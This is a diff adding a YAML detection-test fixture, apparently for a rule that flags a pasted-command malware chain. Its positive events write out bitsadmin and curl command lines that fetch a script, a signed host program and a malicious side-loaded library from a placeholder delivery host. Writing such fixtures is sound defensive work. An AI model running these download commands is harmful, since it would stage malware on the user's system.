@@ -1,0 +1,29 @@
+evidence:
+  - 'from an address with the path /ue/c/ and starts it'
+  - 'from /ue/x/ a signed Embarcadero program that is saved as vclreg.exe, and from /ue/b/ the malware'
+positives:
+  - name: pasted command
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\bitsadmin.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'bitsadmin /transfer j https://delivery.example/ue/c/4AVJfod7 "C:\Users\kim\AppData\Local\Temp\4AVJfod7.cmd"'
+  - name: host program
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\curl.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclreg.exe https://delivery.example/ue/x/1NbFtKtI'
+  - name: malware
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\curl.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclx370.bpl https://delivery.example/ue/b/1NbFtKtI'
+negatives:
+  - name: another download
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\curl.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'curl.exe -sSL -o setup.exe https://downloads.example.com/latest/setup.exe'
